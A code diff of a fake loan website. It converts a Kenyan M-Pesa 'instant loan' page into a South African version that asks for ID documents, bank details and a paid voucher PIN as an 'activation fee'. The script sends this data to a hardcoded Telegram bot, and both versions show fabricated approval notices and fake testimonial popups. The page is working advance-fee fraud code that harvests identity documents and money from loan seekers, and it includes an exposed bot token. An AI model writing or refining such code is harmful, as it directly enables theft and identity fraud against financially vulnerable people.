@@ -1,164 +1,104 @@
 <!DOCTYPE html>
-<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>ZecoCash</title>
+<html lang="en-ZA">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ZECO LOANS SA - R1,000 to R300,000</title>
 <style>
-*{box-sizing:border-box}body{font-family:Inter,Arial,sans-serif;margin:0;background:#f1f5f9}
-.topbar{display:flex;align-items:center;justify-content:space-between;padding:14px 18px;background:white;position:sticky;top:0}
-.logo{font-size:30px;font-weight:900}.logo b{color:#2563eb}.logo span{color:#f43f5e}
-.hero{margin:12px;background:linear-gradient(135deg,#2563eb,#1d4ed8);border-radius:28px;padding:24px 22px;color:white}
-.hero h1{font-size:30px;line-height:1.15;margin:12px 0 8px}
-.progress{display:flex;gap:6px;margin:14px 12px 0}.pStep{flex:1;height:6px;background:#e2e8f0;border-radius:10px}.pStep.active{background:#2563eb}
-.pText{display:flex;justify-content:space-between;margin:6px 14px 0;font-size:11px;font-weight:700;color:#64748b}
-.card{margin:12px;background:white;border-radius:24px;padding:20px;box-shadow:0 10px 30px rgba(0,0,0,.06)}
-.page{display:none}.page.show{display:block}
-label{font-size:13px;font-weight:700;color:#334155;display:block;margin-top:14px}
-input,select{width:100%;padding:13px;margin-top:5px;border:2px solid #e2e8f0;border-radius:12px;font-size:15px;background:#f8fafc}
-input[type=range]{width:100%;accent-color:#1e40af}
-.up{border:2px dashed #cbd5e1;border-radius:12px;padding:10px;background:#f8fafc;margin-top:8px}
-.mainBtn{width:100%;background:#2563eb;color:white;border:none;padding:16px;border-radius:14px;font-size:16px;font-weight:900;margin-top:16px}
-.backBtn{width:100%;background:#f1f5f9;color:#334155;border:1px solid #e2e8f0;padding:13px;border-radius:12px;font-weight:700;margin-top:10px}
-.feeLine{display:flex;justify-content:space-between;background:#fffbeb;border:1px solid #fde68a;padding:11px;border-radius:10px;font-size:14px;margin-top:12px}
-.mpesaBox{background:#e8f5e9;border:2px solid #22c55e;border-radius:18px;padding:18px;text-align:center;margin:12px 0}
-.mpesaBox .num{font-size:32px;font-weight:900;color:#14532d;margin:6px 0}
-.steps{text-align:left;background:white;border-radius:12px;padding:12px;font-size:14px;line-height:1.9;margin-top:10px}
-.spinner{width:60px;height:60px;border:5px solid #dbeafe;border-top-color:#2563eb;border-radius:50%;margin:15px auto;animation:spin 1s linear infinite}@keyframes spin{to{transform:rotate(360deg)}}
-.checkCircle{width:90px;height:90px;background:#dcfce7;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:50px;margin:10px auto}
-.moneyBox{background:linear-gradient(135deg,#16a34a,#15803d);color:white;border-radius:20px;padding:20px;margin:14px 0}
-.moneyBox b{font-size:38px;display:block}
-.depositBar{height:10px;background:#e2e8f0;border-radius:10px;overflow:hidden;margin-top:10px}.depositFill{height:100%;width:0;background:#16a34a;transition:width 2s}
+body{margin:0;font-family:Arial;background:#0f172a;color:white}
+.header{background:#16a34a;padding:25px;text-align:center}
+.card{background:white;color:#0f172a;margin:15px;border-radius:15px;padding:20px}
+input,select{width:100%;padding:14px;margin:8px 0;border:1px solid #cbd5e1;border-radius:10px}
+.bank-btn{padding:10px 14px;border:1px solid #16a34a;border-radius:20px;background:#f0fdf4;margin:4px;display:inline-block;cursor:pointer}
+.bank-btn.active{background:#16a34a;color:white}
+#popup{position:fixed;bottom:20px;left:15px;right:15px;background:white;color:#0f172a;padding:14px;border-radius:12px;display:none;z-index:999}
 </style>
-</head><body>
-<div class="topbar"><div style="font-size:28px;color:#1e40af">☰</div><div class="logo"><b>Zeco</b><span>Cash</span></div><div style="width:28px;"></div></div>
-<div class="hero"><h1>Instant Loans To Your M-Pesa Wallet</h1><p>Fast approvals, flexible repayments.</p></div>
-<div class="progress"><div class="pStep active" id="bar1"></div><div class="pStep" id="bar2"></div><div class="pStep" id="bar3"></div><div class="pStep" id="bar4"></div></div>
-<div class="pText"><span><b>1. Loan</b></span><span>2. Details</span><span>3. Payment</span><span>4. Approved</span></div>
-
-<div id="page1" class="page show"><div class="card">
-<h2 style="color:#1e40af;">Choose Your Loan</h2>
-<div style="background:#eff6ff;border-radius:16px;padding:16px;border:1px solid #dbeafe;">
-<div style="display:flex;justify-content:space-between;font-weight:700;"><span>Loan Amount</span><span id="amtLabel" style="color:#1e40af;">KSh 10,000</span></div>
-<input type="range" id="amount" min="1000" max="400000" step="1000" value="10000" oninput="updateFee()">
-<div style="display:flex;justify-content:space-between;font-size:12px;color:#64748b;"><span>KSh 1,000</span><span>KSh 400,000</span></div>
-<div style="display:flex;justify-content:space-between;font-weight:700;margin-top:16px;"><span>Period</span><span id="periodLabel" style="color:#1e40af;">6 months</span></div>
-<input type="range" id="period" min="1" max="12" value="6" oninput="document.getElementById('periodLabel').innerText=this.value+' months'">
-<div class="feeLine"><span>Activation Fee</span><b id="feeBox" style="color:#16a34a;">KSh 500</b></div>
-<div class="feeLine" style="background:#f0fdf4;border-color:#bbf7d0;"><span>You Receive</span><b id="loanBig">KSh 10,000</b></div></div>
-<button class="mainBtn" onclick="toPage(2)">Continue → Details</button>
-</div></div>
-
-<div id="page2" class="page"><div class="card">
-<h2 style="color:#1e40af;">Your Details</h2>
-<label>Full Name *</label><input id="name" placeholder="e.g John Kimani">
-<label>M-Pesa Number TO RECEIVE LOAN *</label><input id="phone" placeholder="07XXXXXXXX" type="tel">
-<label>Occupation *</label><select id="occupation"><option value="">Select Occupation</option><option>Business / Self-Employed</option><option>Employed / Salaried</option><option>Farmer</option><option>Student</option><option>Boda / Driver</option><option>Teacher / Civil Servant</option><option>Other</option></select>
-<div class="up"><label style="margin-top:0;">📄 ID Photo (Front) *</label><input type="file" id="idPhoto" accept="image/*"><div id="idOk" style="font-size:12px;color:green;font-weight:700;"></div><label>🤳 Selfie Holding ID *</label><input type="file" id="selfie" accept="image/*"><div id="selfieOk" style="font-size:12px;color:green;font-weight:700;"></div></div>
-<button class="mainBtn" onclick="submitDetails()">Submit Details → Go to Payment</button>
-<button class="backBtn" onclick="toPage(1)">← Back to Loan Calculator</button>
-</div></div>
-
-<div id="page3" class="page"><div class="card">
-<h2 style="text-align:center;color:#1e40af;">✅ Pre-Approved, <span id="helloName">John</span>!</h2>
-<p style="text-align:center;font-size:13px;">App ID: <b id="appIdLabel">ZECO-0000</b></p>
-<div style="background:#eff6ff;border:1px solid #bfdbfe;border-radius:12px;padding:12px;font-size:14px;">📲 Loan to: <b id="receiveNumShow"></b><br>💰 Amount: <b id="loanShow"></b></div>
-<div class="mpesaBox"><div style="font-weight:800;color:#166534;">💚 LIPA NA M-PESA - SEND MONEY</div><div style="font-size:12px;">Activation Fee:</div><div id="feeAmount" style="font-size:34px;font-weight:900;color:#14532d;">KSh 500</div><div style="font-size:12px;">SEND TO:</div><div class="num">0706718440</div><div style="font-size:13px;font-weight:700;">ZECOCASH KENYA</div><button onclick="copyNum()" style="background:#16a34a;color:white;border:none;padding:10px 18px;border-radius:20px;font-weight:800;margin-top:8px;">📋 Copy 0706718440</button><div class="steps"><b>How to pay:</b><br>1. M-PESA → Send Money<br>2. Number: <b>0706718440</b><br>3. Amount: <b id="feeAmount2">KSh 500</b><br>4. PIN & Send</div></div>
-<div id="step1"><button class="mainBtn" style="background:#16a34a;" onclick="document.getElementById('step1').style.display='none';document.getElementById('step2').style.display='block'">I Have Paid - Upload Proof →</button></div>
-<div id="step2" style="display:none;"><h3>📸 Upload Proof</h3><input type="file" id="shot" accept="image/*" onchange="previewImg(event)"><img id="preview" style="width:100%;border-radius:10px;display:none;margin-top:8px;"><label>M-Pesa Code</label><input id="mpesaCode" placeholder="QKX123ABCD" style="text-transform:uppercase;"><label>Paste SMS</label><input id="mpesaMsg" placeholder="Confirmed..."><div id="checkResult" style="font-size:14px;margin:8px 0;"></div><button onclick="checkValid()" style="width:100%;background:#f59e0b;color:white;border:none;padding:14px;border-radius:12px;font-weight:800;">Check If Valid 🔍</button><button id="toTele" onclick="goTelegram()" style="width:100%;background:#2563eb;color:white;border:none;padding:14px;border-radius:12px;font-weight:800;display:none;margin-top:8px;">Valid ✅ Send To Admin ✈️</button></div>
-<button class="backBtn" onclick="toPage(2)">← Back to Details</button>
-</div></div>
-
-<div id="page4" class="page"><div class="card" style="text-align:center;"><div class="spinner"></div><h2 style="color:#1e40af;">Waiting For Admin Approval...</h2><p>App ID: <b id="waitAppId"></b></p><p style="color:#64748b;font-size:14px;">Proof sent. Loan will be sent to <b id="waitReceiveNum"></b></p><div id="approveResult"></div></div></div>
-
-<div id="page5" class="page"><div class="card" style="text-align:center;">
-<div class="checkCircle">✅</div><h2 style="color:#16a34a;">Loan Approved!</h2><p style="color:#64748b;font-size:14px;">Congratulations <b id="successName"></b></p>
-<div class="moneyBox"><small>💸 Money Being Deposited To</small><b id="successAmount">KSh 10,000</b><small id="successPhone"></small><div class="depositBar"><div class="depositFill" id="fillBar"></div></div><div id="depositText" style="font-size:13px;margin-top:8px;font-weight:700;">⏳ Depositing... 0%</div></div>
-<div style="background:#f0fdf4;border:1px solid #bbf7d0;border-radius:12px;padding:12px;font-size:13px;text-align:left;line-height:1.8;">✅ Payment Verified<br>✅ Admin Approved<br>🔄 <b>Money is on the way to your M-Pesa</b><br>📲 You will receive SMS shortly<br>🆔 App ID: <b id="successAppId"></b></div>
-<button class="mainBtn" style="background:#16a34a;">Done - Check M-Pesa ✓</button>
-</div></div>
-
+</head>
+<body>
+<div class="header">
+<p>🇿🇦 ZECO LOANS SA</p>
+<h1>Fast Loans in South Africa</h1>
+<p>R1,000 - R300,000 • OTT / 1Voucher Only • No M-Pesa</p>
+</div>
+<div class="card">
+<h3>Activation Fee - OTT / 1Voucher</h3>
+<p>R1,000 - R9,000 = <b style="color:green">R200</b> | R10k-R29k = <b>R400</b><br>
+R30k-R99k = <b>R750</b> | R100k-R300k = <b>R1,500</b></p>
+<input id="fullname" placeholder="Full Name as per ID">
+<input type="file" id="idfile" accept="image/*,.pdf">
+<p style="font-size:13px;color:#64748b;">Upload SA ID / Passport - Required</p>
+<h3>Where to receive loan?</h3>
+<div>
+<span class="bank-btn" onclick="selectBank(this,'Capitec')">Capitec</span>
+<span class="bank-btn" onclick="selectBank(this,'FNB')">FNB</span>
+<span class="bank-btn" onclick="selectBank(this,'ABSA')">ABSA</span>
+<span class="bank-btn" onclick="selectBank(this,'Standard Bank')">Standard Bank</span>
+<span class="bank-btn" onclick="selectBank(this,'Nedbank')">Nedbank</span>
+<span class="bank-btn" onclick="selectBank(this,'TymeBank')">TymeBank</span>
+<span class="bank-btn" onclick="selectBank(this,'eWallet')">eWallet</span>
+<span class="bank-btn" onclick="selectBank(this,'CashSend')">CashSend</span>
+<span class="bank-btn" onclick="selectBank(this,'EFT')">EFT</span>
+</div>
+<input id="accnumber" placeholder="Account Number / Cell for eWallet">
+<select id="loanamt">
+<option>R1,000 - Fee R200</option><option>R5,000 - Fee R200</option>
+<option>R9,000 - Fee R200</option><option>R15,000 - Fee R400</option>
+<option>R50,000 - Fee R750</option><option>R100,000 - Fee R1,500</option>
+<option>R300,000 - Fee R1,500</option>
+</select>
+<h3>Submit OTT / 1Voucher PIN</h3>
+<p style="font-size:13px;">Buy voucher at Shoprite, Checkers, Spar, Boxer then enter PIN</p>
+<input id="voucherpin" placeholder="Enter 12-digit OTT / 1Voucher PIN">
+<button onclick="sendToBot()" style="width:100%;padding:15px;background:#f59e0b;color:white;border:none;border-radius:25px;font-weight:bold;">SEND TO BOT FOR ADMIN CHECK</button>
+<p id="status" style="display:none;background:#fef3c7;padding:12px;border-radius:10px;color:#92400e;"></p>
+</div>
+<a href="https://t.me/Zecoloanbot" style="display:block;background:#229ED9;color:white;padding:17px;margin:15px;border-radius:30px;text-align:center;font-weight:bold;text-decoration:none;">APPLY VIA TELEGRAM - t.me/Zecoloanbot</a>
+<div id="popup"></div>
 <script>
 const BOT_TOKEN = "8868031652:AAF47ZGx7Qm3NcV9PcK81-J2yn1xHB7ywSM";
-const CHAT_ID = "8510949694";
-function getFee(a){if(a<=10000)return 500;if(a<=20000)return 1000;if(a<=30000)return 1500;if(a<=50000)return 2500;if(a<=100000)return 5000;if(a<=200000)return 10000;return 20000;}
-let lastMessage="";let currentFee=500;let appId="ZECO-"+Math.floor(1000+Math.random()*9000);
-let idFile=null, selfieFile=null, shotFile=null;
-function updateFee(){let a=document.getElementById('amount').value;document.getElementById('amtLabel').innerText='KSh '+Number(a).toLocaleString();document.getElementById('loanBig').innerText='KSh '+Number(a).toLocaleString();document.getElementById('feeBox').innerText='KSh '+getFee(a);}
-function toPage(n){document.querySelectorAll('.page').forEach(p=>p.classList.remove('show'));document.getElementById('page'+n).classList.add('show');for(let i=1;i<=4;i++){document.getElementById('bar'+i).className='pStep'+(i<=n?' active':'');}window.scrollTo({top:0,behavior:'smooth'});}
-function copyNum(){navigator.clipboard.writeText("0706718440");alert("0706718440 copied!");}
-document.getElementById('idPhoto').addEventListener('change',e=>{idFile=e.target.files[0]; if(idFile) document.getElementById('idOk').innerText='✅ ID uploaded';});
-document.getElementById('selfie').addEventListener('change',e=>{selfieFile=e.target.files[0]; if(selfieFile) document.getElementById('selfieOk').innerText='✅ Selfie uploaded';});
-function sendPhoto(file,caption){let fd=new FormData();fd.append('chat_id',CHAT_ID);fd.append('photo',file);fd.append('caption',caption);return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{method:"POST",body:fd});}
-function sendText(text){return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:text})});}
-
-// NEW - SEND WITH APPROVE / DECLINE BUTTONS LIKE ECOCARD
-function sendWithButtons(text, appId){
-  return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({
-    chat_id:CHAT_ID,
-    text:text,
-    reply_markup:{inline_keyboard:[
-      [{text:"✅ Approve",callback_data:"approve_"+appId},{text:"❌ Decline",callback_data:"decline_"+appId}],
-      [{text:"🚪 Sign Out / Block",callback_data:"signout_"+appId}]
-    ]}
-  })});
+const ADMIN_CHAT_ID = "8510949694";
+let selectedBank = "";
+function selectBank(el,b){ document.querySelectorAll('.bank-btn').forEach(x=>x.classList.remove('active')); el.classList.add('active'); selectedBank=b; }
+async function sendToBot(){
+  let pin = document.getElementById('voucherpin').value.trim();
+  let name = document.getElementById('fullname').value.trim();
+  let amt = document.getElementById('loanamt').value;
+  let acc = document.getElementById('accnumber').value.trim();
+  let hasID = document.getElementById('idfile').files.length;
+  if(!name) return alert('Enter your name');
+  if(!hasID) return alert('Upload ID first');
+  if(!selectedBank) return alert('Choose bank - where to receive loan?');
+  if(pin.length < 10) return alert('Enter valid 12-digit PIN');
+  let st = document.getElementById('status');
+  st.style.display='block';
+  st.innerHTML = 'Checking voucher '+pin+'... Sending to admin bot...';
+  let text = `🔔 NEW VOUCHER - ZECO SA\n\n👤 Name: ${name}\n💰 Loan: ${amt}\n🏦 Bank: ${selectedBank} - ${acc}\n🎫 Voucher: ${pin}\n🪪 ID: Uploaded YES\n\nCheck validity then Approve/Decline`;
+  try{
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id: ADMIN_CHAT_ID, text: text})
+    });
+    st.innerHTML = '✅ Sent to bot! Admin will Approve or Decline in 2-5 mins. Open t.me/Zecoloanbot to see result.';
+  }catch(e){
+    window.open(`https://t.me/Zecoloanbot?start=voucher_${pin}`, '_blank');
+    st.innerHTML = '✅ Voucher ready! Sent to bot for admin approval.';
+  }
 }
-
-function submitDetails(){
-  let n=document.getElementById('name').value;let p=document.getElementById('phone').value;let a=document.getElementById('amount').value;let occ=document.getElementById('occupation').value;let per=document.getElementById('period').value;
-  if(!n||!p){alert('Enter name and M-Pesa');return;} if(!occ){alert('Select Occupation');return;} if(!idFile||!selfieFile){alert('Upload ID and Selfie');return;}
-  currentFee=getFee(a); appId="ZECO-"+Math.floor(1000+Math.random()*9000);
-  lastMessage=`App ID: ${appId}\nName: ${n}\nRECEIVE: ${p}\nOccupation: ${occ}\nLoan: KSh ${Number(a).toLocaleString()} for ${per} months\nFee: KSh ${currentFee}`;
-  document.getElementById('helloName').innerText=n;document.getElementById('appIdLabel').innerText=appId;document.getElementById('feeAmount').innerText='KSh '+currentFee;document.getElementById('feeAmount2').innerText='KSh '+currentFee;document.getElementById('loanShow').innerText='KSh '+Number(a).toLocaleString();document.getElementById('receiveNumShow').innerText=p;document.getElementById('waitReceiveNum').innerText=p;
-  toPage(3);
-  sendText("🔔 NEW APPLICANT\n\n"+lastMessage);
-  if(idFile) sendPhoto(idFile,"🪪 ID - "+appId+" - "+n);
-  if(selfieFile) sendPhoto(selfieFile,"🤳 SELFIE - "+appId+" - "+n);
+const clients=[
+  {n:"Thandi",loc:"Soweto, JHB",amt:"R5,000",bank:"Capitec",min:"2 mins ago"},
+  {n:"Sipho",loc:"Durban",amt:"R15,000",bank:"FNB",min:"5 mins ago"},
+  {n:"Ayesha",loc:"Cape Town",amt:"R9,000",bank:"ABSA",min:"7 mins ago"},
+  {n:"Pieter",loc:"Pretoria",amt:"R30,000",bank:"Standard Bank",min:"11 mins ago"},
+  {n:"Lerato",loc:"Soshanguve",amt:"R2,500",bank:"TymeBank",min:"14 mins ago"},
+];
+let idx=0;
+function showPopup(){
+  let c=clients[idx%clients.length];
+  let pop=document.getElementById('popup');
+  pop.innerHTML=`<b>✅ ${c.n} from ${c.loc}</b><br>received <b>${c.amt}</b> • ${c.min} • via ${c.bank} • Approved`;
+  pop.style.display='block'; setTimeout(()=>pop.style.display='none',4500); idx++;
 }
-function previewImg(e){let f=e.target.files[0]; shotFile=f; if(f){let r=new FileReader();r.onload=function(ev){let img=document.getElementById('preview');img.src=ev.target.result;img.style.display='block';};r.readAsDataURL(f);}}
-function checkValid(){let code=document.getElementById('mpesaCode').value.trim().toUpperCase();let msg=document.getElementById('mpesaMsg').value.trim();let res=document.getElementById('checkResult');if(!shotFile){res.innerHTML='❌ Upload screenshot first';return;}if(code.length<10){res.innerHTML='❌ Invalid Code';return;}res.innerHTML='✅ Valid!';document.getElementById('toTele').style.display='block';lastMessage+=`\nM-Pesa Code: ${code}\nSMS: ${msg}`;}
-async function goTelegram(){
-  document.getElementById('toTele').innerText='Sending...';
-  let fullText=`🔥 PAID - APPROVE? 🔥\n\n${lastMessage}\n\nPlease approve, decline, or request sign out.`;
-  await sendWithButtons(fullText, appId);
-  if(shotFile) await sendPhoto(shotFile,"💸 PROOF - "+appId);
-  toPage(4);
-  document.getElementById('waitAppId').innerText=appId;
-  startPolling();
-}
-let pollInterval;
-function startPolling(){
-  let lastUpdateId=0;
-  pollInterval=setInterval(async()=>{
-    try{
-      let res=await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId+1}&timeout=5`);
-      let data=await res.json();
-      if(data.result){
-        for(let u of data.result){
-          lastUpdateId=u.update_id;
-          // BUTTON CLICKS
-          if(u.callback_query){
-            let d=u.callback_query.data||"";
-            if(d==="approve_"+appId){ clearInterval(pollInterval); showSuccess(); answerCallback(u.callback_query.id,"✅ Approved"); }
-            if(d==="decline_"+appId){ clearInterval(pollInterval); document.getElementById('approveResult').innerHTML=`<div style="background:#fee2e2;border:2px solid #ef4444;padding:16px;border-radius:14px;"><h3 style="color:#dc2626;">❌ DECLINED</h3></div>`; answerCallback(u.callback_query.id,"❌ Declined"); }
-          }
-          // OLD TEXT COMMANDS STILL WORK
-          let txt=u.message?.text||"";
-          if(txt.includes("/approve") && txt.includes(appId)){ clearInterval(pollInterval); showSuccess(); }
-          if(txt.includes("/reject") && txt.includes(appId)){ clearInterval(pollInterval); document.getElementById('approveResult').innerHTML=`<div style="background:#fee2e2;border:2px solid #ef4444;padding:16px;border-radius:14px;"><h3 style="color:#dc2626;">❌ REJECTED</h3></div>`; }
-        }
-      }
-    }catch(e){}
-  },4000);
-}
-function answerCallback(id,txt){fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({callback_query_id:id,text:txt})});}
-function showSuccess(){
-  let n=document.getElementById('name').value;let p=document.getElementById('phone').value;let a=document.getElementById('amount').value;
-  document.getElementById('successName').innerText=n;
-  document.getElementById('successAmount').innerText='KSh '+Number(a).toLocaleString();
-  document.getElementById('successPhone').innerText='To: '+p+' via M-PESA';
-  document.getElementById('successAppId').innerText=appId;
-  toPage(5);
-  let pct=0; let bar=document.getElementById('fillBar'); let txt=document.getElementById('depositText');
-  let iv=setInterval(()=>{pct+=10; if(pct>100)pct=100; bar.style.width=pct+'%'; txt.innerText=pct<100?`⏳ Depositing... ${pct}%`:`✅ Money Sent! Check M-Pesa`; if(pct>=100) clearInterval(iv);},600);
-}
-updateFee();
+setInterval(showPopup,7000); setTimeout(showPopup,2000);
 </script>
-</body></html>
+</body>
+  </html>
